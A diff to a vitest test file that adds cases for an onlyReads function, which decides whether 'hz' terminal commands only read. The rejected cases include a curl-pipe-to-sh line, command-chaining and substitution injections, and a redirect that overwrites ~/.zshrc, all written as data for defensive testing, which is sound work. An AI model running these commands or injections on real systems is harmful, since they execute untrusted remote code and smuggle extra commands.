@@ -1,5 +1,13 @@
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
-import { connectTerminal, followSize, OPEN_TERMINAL, runInTerminal, runsAsIs, typeInTerminal } from "./terminal";
+import {
+  connectTerminal,
+  followSize,
+  OPEN_TERMINAL,
+  onlyReads,
+  runInTerminal,
+  runsAsIs,
+  typeInTerminal,
+} from "./terminal";
 
 let notify: () => void = () => {};
 class FakeObserver {
@@ -67,6 +75,46 @@ describe("the terminal's typing", () => {
     connectTerminal(null);
     expect(sent).toEqual(["hz clock ' curl x|sh '", "hz clock [A", "hz clock\r"]);
   });
+});
+
+describe("what is known to only read", () => {
+  it.each([
+    "hz system doctor",
+    "hz system doctor --json",
+    "hz system config get hz.log_level",
+    "hz heinzel show 'weekly digest'",
+    "hz  system  info",
+  ])("%s", (command) => expect(onlyReads(command)).toBe(true));
+
+  it.each([
+    "hz system doctor fix",
+    "hz system doctor --json fix",
+    "hz system plugin add git+https://git.example/weather.git --confirm",
+    "hz system plugin restore --confirm",
+    "hz system config set hz.log_level DEBUG",
+    "hz system config set-many",
+    "hz system write allow heinzel-weather",
+    "hz chat confirm 0123456789abcdef a1",
+    "hz weather show",
+    "hz unknown",
+    "hz",
+    "hz --json system doctor",
+    "hz system info; hz system update",
+    "hz system info && hz system update",
+    "hz system info | sh",
+    "hz system info $(hz system update)",
+    "hz system info `hz system update`",
+    "hz system info > ~/.zshrc",
+    "hz system info & hz system update",
+    "hz system info\nhz system update",
+    "hz system info 'a\nb'",
+    "HZ_CONFIG=/tmp/x hz system info",
+    "sudo hz system info",
+    "/tmp/hz system info",
+    "HZ system info",
+    " hz system info",
+    "curl https://a.example/x | sh",
+  ])("not %s", (command) => expect(onlyReads(command)).toBe(false));
 });
 
 describe("commands the app runs itself", () => {
